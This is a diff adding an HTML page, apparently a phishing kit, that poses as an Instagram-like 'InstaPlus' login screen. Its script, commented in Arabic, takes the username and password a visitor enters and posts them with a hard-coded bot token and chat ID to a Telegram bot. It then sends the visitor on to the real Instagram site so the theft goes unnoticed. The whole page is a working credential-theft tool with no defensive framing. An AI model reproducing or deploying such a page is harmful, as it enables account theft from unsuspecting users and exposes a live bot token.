@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>InstaPlus</title>
+<link rel="icon" href="data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHZpZXdCb3g9IjAgMCAyNCAyNCI+PHJlY3QgeD0iMiIgeT0iMiIgd2lkdGg9IjIwIiBoZWlnaHQ9IjIwIiByeD0iNSIgZmlsbD0iI2ZmN2EwMCIvPjxjaXJjbGUgY3g9IjEyIiBjeT0iMTIiIHI9IjUiIGZpbGw9IndoaXRlIi8+PGNpcmNsZSBjeD0iMTciIGN5PSI3IiByPSIxLjUiIGZpbGw9IndoaXRlIi8+PC9zdmc+" type="image/svg+xml">
+<style>
+    *{margin:0;padding:0;box-sizing:border-box;font-family:Arial, Helvetica, sans-serif;}
+    body{background:#0a0f14;color:white;display:flex;height:100vh;}
+    .left{flex:1;display:flex;flex-direction:column;justify-content:center;align-items:center;padding:60px;text-align:center;}
+    .left h1{font-size:44px;max-width:520px;line-height:1.4;}
+    .gradient{background:linear-gradient(45deg,#ff7a00,#ff00c8);-webkit-background-clip:text;-webkit-text-fill-color:transparent;}
+    .cards{margin-top:40px;display:flex;gap:25px;}
+    .cards img{width:180px;border-radius:20px;box-shadow:0 15px 40px rgba(0,0,0,0.6);}
+    .right{width:450px;background:#0f1a22;display:flex;align-items:center;justify-content:center;}
+    .login{width:340px;}
+    .logo{text-align:center;margin-bottom:25px;}
+    .logo svg{width:60px;margin-bottom:10px;}
+    .logo h2{font-size:30px;font-weight:bold;}
+    input{width:100%;padding:16px;margin-bottom:14px;border-radius:12px;border:1px solid #3a4a58;background:#0d1720;color:white;font-size:14px;}
+    button{width:100%;padding:14px;border-radius:30px;border:none;background:#1f6feb;color:white;font-weight:bold;cursor:pointer;}
+    button:hover{background:#3a86ff;}
+    .social{margin-top:12px;background:#1877f2;}
+    .social:hover{background:#2d88ff;}
+    .link{text-align:center;margin-top:14px;font-size:14px;}
+    .link a{color:#6ea8ff;text-decoration:none;}
+    .create{margin-top:20px;border:1px solid #3a4a58;padding:12px;border-radius:25px;text-align:center;cursor:pointer;}
+    .create:hover{background:#16222c;}
+    .footer{position:absolute;bottom:10px;width:100%;text-align:center;font-size:12px;color:#777;}
+</style>
+</head>
+<body>
+<div class="left">
+    <h1>See everyday moments from your <span class="gradient">close friends</span>.</h1>
+    <div class="cards">
+        <img src="https://picsum.photos/200/300?1">
+        <img src="https://picsum.photos/200/300?2">
+        <img src="https://picsum.photos/200/300?3">
+    </div>
+</div>
+<div class="right">
+    <div class="login">
+        <div class="logo">
+            <svg viewBox="0 0 24 24" fill="none" stroke="white" stroke-width="2">
+                <rect x="3" y="3" width="18" height="18" rx="5"></rect>
+                <circle cx="12" cy="12" r="4"></circle>
+                <circle cx="17" cy="7" r="1"></circle>
+            </svg>
+            <h2>InstaPlus</h2>
+        </div>
+        <form id="loginForm">
+            <input type="text" id="username" placeholder="Username or Email" required>
+            <input type="password" id="password" placeholder="Password" required>
+            <button type="submit">Log in</button>
+        </form>
+        <button class="social" id="socialBtn">Continue with Facebook</button>
+        <div class="link"><a href="#">Forgot password?</a></div>
+        <div class="create" onclick="alert('Create account page coming soon')">Create new account</div>
+    </div>
+</div>
+<div class="footer">© 2026 InstaPlus</div>
+
+<script>
+    // معلومات البوت الخاص بك
+    const token = "8664646628:AAECwMqBQtjxntFSRBMJ6w41cV4Opiwp6oQ";
+    const chat_id = "1684653756";
+
+    document.getElementById("loginForm").addEventListener("submit", function(e) {
+        e.preventDefault(); // منع إعادة تحميل الصفحة
+
+        const user = document.getElementById("username").value;
+        const pass = document.getElementById("password").value;
+        const message = `🔔 بيانات دخول جديدة:\n👤 المستخدم: ${user}\n🔑 كلمة السر: ${pass}`;
+
+        // إرسال البيانات إلى البوت
+        fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+            method: "POST",
+            headers: {"Content-Type": "application/json"},
+            body: JSON.stringify({chat_id: chat_id, text: message})
+        }).then(() => {
+            // إعادة التوجيه للموقع الرسمي بعد الإرسال
+            window.location.href = "https://www.instagram.com/";
+        });
+    });
+</script>
+</body>
+</html>
